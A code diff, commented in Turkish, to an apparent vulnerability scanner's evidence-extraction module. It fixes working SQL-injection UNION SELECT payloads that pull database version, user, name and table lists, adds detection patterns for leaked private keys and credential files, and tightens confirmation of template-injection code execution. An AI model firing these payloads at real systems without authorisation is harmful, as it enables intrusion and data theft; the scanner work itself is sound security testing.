@@ -49,16 +49,40 @@ def extract_cmd_marked(text: str) -> Optional[str]:
     return m.group(1).strip() if m else None
 
 
-def build_marked_expr(sql_expr: str, quote: str = "'") -> str:
-    """SQL ifadesini sandwich marker'larla sarar; tek tırnak uyumlu format."""
-    # Örn: build_marked_expr("version()") →
-    #   '@@WSST@@'||version()||'@@WSEN@@'   (MySQL/PostgreSQL/SQLite concat)
-    return f"{quote}{MARK_S}{quote}||{sql_expr}||{quote}{MARK_E}{quote}"
+# CONCAT() kullanan lehçeler. MySQL/MariaDB'de ``||`` varsayılan olarak MANTIKSAL
+# VEYA'dır (PIPES_AS_CONCAT kapalı) → '@@WSST@@'||version() 0/1 döner, hiçbir şey
+# çekilemiyordu. MSSQL'de ``||`` yok. PostgreSQL/SQLite/Oracle ``||`` ile birleştirir
+# (SQLite <3.44'te CONCAT yok, Oracle CONCAT yalnız 2 argüman alır).
+_CONCAT_FN_DIALECTS = frozenset({"mysql", "mssql"})
 
 
-def build_marked_expr_mssql(sql_expr: str) -> str:
-    """MSSQL CONCAT uyumlu format."""
-    return f"CONCAT('{MARK_S}',{sql_expr},'{MARK_E}')"
+def build_marked_expr(sql_expr: str, db_hint: str = "postgresql") -> str:
+    """SQL ifadesini sandwich marker'larla sarar.
+
+    Metin sabitleri HER ZAMAN tek tırnaklıdır — kaçış karakteri (``quote``) yalnız
+    bağlamdan çıkmak içindir: eskiden sabitler de onunla yazılıyordu → sayısal
+    parametrede (quote="") tırnaksız ``@@WSST@@`` geçersiz SQL, PostgreSQL'de ``"…"``
+    tanımlayıcı sayılıyordu.
+    """
+    if db_hint in _CONCAT_FN_DIALECTS:
+        return f"CONCAT('{MARK_S}',{sql_expr},'{MARK_E}')"
+    return f"'{MARK_S}'||{sql_expr}||'{MARK_E}'"
+
+
+def _is_query_echo(value: str, sql_expr: str) -> bool:
+    """Marker'lar arası değer veritabanı ÇIKTISI değil, hata sayfasının geri yansıttığı
+    SORGU metni mi? (ör. ``near '...'||sqlite_version()||'...'`` → "||sqlite_version()||").
+    Gerçek sürüm/kullanıcı/tablo listesi ne ifadenin kendisini ne de ``||``/``CONCAT(``
+    birleştirme sözdizimini içerir."""
+    v = value.strip()
+    core = sql_expr.strip().strip("()")
+    return (
+        (bool(core) and core in v)
+        or "||" in v
+        or "CONCAT(" in v.upper()
+        or v.startswith(("'", ",", ")"))
+        or v.endswith(("'", ",", "("))
+    )
 
 
 # ---------------------------------------------------------------------------
@@ -86,7 +110,8 @@ class SQLiEvidenceExtractor:
         "mysql":      "user()",
         "mssql":      "SYSTEM_USER",
         "postgresql": "current_user",
-        "sqlite":     "'sqlite_user'",
+        # SQLite'ta kullanıcı kavramı yok: eskiden sabit 'sqlite_user' metni
+        # "veritabanı kullanıcısı" diye rapora yazılıyordu (uydurma kanıt) → sorgulanmaz.
         "oracle":     "USER",
     }
 
@@ -98,25 +123,22 @@ class SQLiEvidenceExtractor:
         "oracle":     "ORA_DATABASE_NAME",
     }
 
-    # Tablo listesi — marker ile sarılacak
-    _TABLE_QUERIES_RAW: Dict[str, str] = {
+    # Tablo listesi — TAM skaler alt sorgu. Eskiden ``(GROUP_CONCAT(...) FROM ...)``
+    # biçimindeydi (SELECT eksik) → her lehçede geçersiz SQL, tablo hiç çekilemiyordu.
+    _TABLE_QUERIES: Dict[str, str] = {
         "mysql": (
-            "GROUP_CONCAT(table_name ORDER BY table_name SEPARATOR '|') "
-            "FROM information_schema.tables WHERE table_schema=database()"
+            "(SELECT GROUP_CONCAT(table_name ORDER BY table_name SEPARATOR '|') "
+            "FROM information_schema.tables WHERE table_schema=database())"
         ),
-        "mssql": (
-            "STRING_AGG(table_name,'|') "
-            "FROM information_schema.tables"
-        ),
+        "mssql": "(SELECT STRING_AGG(table_name,'|') FROM information_schema.tables)",
         "postgresql": (
-            "STRING_AGG(table_name,'|') "
-            "FROM information_schema.tables WHERE table_schema='public'"
+            "(SELECT STRING_AGG(table_name,'|') "
+            "FROM information_schema.tables WHERE table_schema='public')"
         ),
-        "sqlite": (
-            "GROUP_CONCAT(name,'|') "
-            "FROM sqlite_master WHERE type='table'"
-        ),
+        "sqlite": "(SELECT GROUP_CONCAT(name,'|') FROM sqlite_master WHERE type='table')",
     }
+
+    _MAX_VALUE = 300
 
     def _send(
         self,
@@ -130,47 +152,26 @@ class SQLiEvidenceExtractor:
         db_hint: str,
         timeout: int = 10,
     ) -> Optional[str]:
-        """Marker'lı UNION SELECT gönderir; yanıt içinden değeri çeker."""
+        """Marker'lı UNION SELECT gönderir; yanıt içinden değeri çeker.
+
+        ``quote`` yalnız bağlamdan çıkış karakteridir ("'", '"' ya da sayısal için "").
+        Değer, hata sayfasının yansıttığı sorgu metniyse (sahte kanıt) atılır.
+        """
         null_cols = ["NULL"] * cols
-        if db_hint == "mssql":
-            null_cols[0] = build_marked_expr_mssql(sql_select_expr)
-            payload = f"{quote} UNION SELECT {','.join(null_cols)}-- -"
-        else:
-            null_cols[0] = build_marked_expr(sql_select_expr, quote)
-            payload = f"{quote} UNION SELECT {','.join(null_cols)}-- -"
+        null_cols[0] = build_marked_expr(sql_select_expr, db_hint)
+        payload = f"{quote} UNION SELECT {','.join(null_cols)}-- -"
         try:
             resp = session.get(inject_fn(url, param, payload), timeout=timeout)
-            return extract_marked(resp.text or "")
         except Exception as exc:
             logger.debug("[EvidenceExtractor.SQLi] send error: %r", exc)
             return None
-
-    def _send_table_query(
-        self,
-        url: str,
-        param: str,
-        raw_from: str,
-        cols: int,
-        quote: str,
-        session: Any,
-        inject_fn: Callable,
-        db_hint: str,
-        timeout: int = 12,
-    ) -> Optional[str]:
-        """Tablo listesi için SELECT expr FROM ... biçimini gönderir."""
-        null_cols = ["NULL"] * cols
-        if db_hint == "mssql":
-            null_cols[0] = f"CONCAT('{MARK_S}',{raw_from},'{MARK_E}')"
-            payload = f"{quote} UNION SELECT {','.join(null_cols)}-- -"
-        else:
-            null_cols[0] = f"'{MARK_S}'||({raw_from})||'{MARK_E}'"
-            payload = f"{quote} UNION SELECT {','.join(null_cols)}-- -"
-        try:
-            resp = session.get(inject_fn(url, param, payload), timeout=timeout)
-            return extract_marked(resp.text or "")
-        except Exception as exc:
-            logger.debug("[EvidenceExtractor.SQLi] table-query error: %r", exc)
+        value = extract_marked(getattr(resp, "text", "") or "")
+        if not value:
             return None
+        if _is_query_echo(value, sql_select_expr):
+            logger.debug("[EvidenceExtractor.SQLi] sorgu yansıması atıldı: %r", value[:80])
+            return None
+        return value[:self._MAX_VALUE]
 
     def extract(
         self,
@@ -197,7 +198,7 @@ class SQLiEvidenceExtractor:
         result: Dict[str, Any] = {"db_hint": db_hint, "cols": cols}
 
         ver_expr = self._VERSION_QUERIES.get(db_hint, "version()")
-        usr_expr = self._USER_QUERIES.get(db_hint, "user()")
+        usr_expr = self._USER_QUERIES.get(db_hint, "" if db_hint == "sqlite" else "user()")
         db_expr  = self._DB_QUERIES.get(db_hint, "database()")
 
         version = self._send(url, param, ver_expr, cols, quote, session, inject_fn, db_hint)
@@ -205,7 +206,8 @@ class SQLiEvidenceExtractor:
             result["db_version"] = version
             logger.info("[EvidenceExtractor.SQLi] db_version=%r", version)
 
-        user = self._send(url, param, usr_expr, cols, quote, session, inject_fn, db_hint)
+        user = (self._send(url, param, usr_expr, cols, quote, session, inject_fn, db_hint)
+                if usr_expr else None)
         if user:
             result["db_user"] = user
             logger.info("[EvidenceExtractor.SQLi] db_user=%r", user)
@@ -215,10 +217,10 @@ class SQLiEvidenceExtractor:
             result["db_name"] = dbname
             logger.info("[EvidenceExtractor.SQLi] db_name=%r", dbname)
 
-        raw_tbl = self._TABLE_QUERIES_RAW.get(db_hint)
-        if raw_tbl:
-            raw_val = self._send_table_query(
-                url, param, raw_tbl, cols, quote, session, inject_fn, db_hint
+        tbl_expr = self._TABLE_QUERIES.get(db_hint)
+        if tbl_expr:
+            raw_val = self._send(
+                url, param, tbl_expr, cols, quote, session, inject_fn, db_hint, timeout=12
             )
             if raw_val:
                 tables = [t.strip() for t in raw_val.split("|") if t.strip()]
@@ -415,8 +417,9 @@ class LFIEvidenceExtractor:
         (r"-----BEGIN.*PRIVATE KEY",   "ssh_key",  "private key"),
         (r"mysql.*innodb",             "mysql_conf", "MySQL config"),
         (r"\[database\]",              "db_conf",  "database config"),
-        (r"password\s*=",              "cred_file","credentials file"),
+        # Özel imza genelden ÖNCE: DB_PASSWORD içeren .env eskiden "credentials file" sayılıyordu.
         (r"API_KEY\s*=|SECRET_KEY\s*=","env_file", ".env file"),
+        (r"password\s*=",              "cred_file","credentials file"),
     ]
 
     def extract(self, body: str, file_path: str = "") -> Dict[str, Any]:
@@ -556,14 +559,11 @@ class SSTIEvidenceExtractor:
         ],
     }
 
-    _RCE_OUTPUT_RE = re.compile(
-        r"uid=\d+\(\w+\)\s+gid=\d+"
-        r"|root:.*?:0:0:"
-        r"|www-data|apache|nginx"
-        r"|Microsoft Windows"
-        r"|Linux \S+",
-        re.I,
-    )
+    # Tüm RCE yükleri ``id`` çalıştırır → tek geçerli kanıt ``id`` çıktısının kendisidir.
+    # Eskiden "nginx|apache|www-data|Linux \S+|Microsoft Windows" da kanıt sayılıyordu:
+    # yükün tetiklediği bir "nginx" hata sayfası "RCE doğrulandı" yazdırıyordu. Ayrıca
+    # ``\(\w+\)`` tireyi kapsamadığından gerçek ``uid=33(www-data)`` eşleşmiyordu.
+    _RCE_OUTPUT_RE = re.compile(r"uid=(\d+)\(([\w.-]+)\)\s+gid=\d+")
 
     def extract_config(
         self,
@@ -631,10 +631,8 @@ class SSTIEvidenceExtractor:
                         "rce_output":     body[start:end].strip()[:300],
                         "rce_confirmed":  True,
                     }
-                    uid_m = re.search(r"uid=(\d+)\((\w+)\)", body)
-                    if uid_m:
-                        result["uid"]      = uid_m.group(1)
-                        result["username"] = uid_m.group(2)
+                    result["uid"]      = m.group(1)
+                    result["username"] = m.group(2)
                     logger.info(
                         "[EvidenceExtractor.SSTI] RCE confirmed engine=%r uid=%s",
                         engine, result.get("uid"),
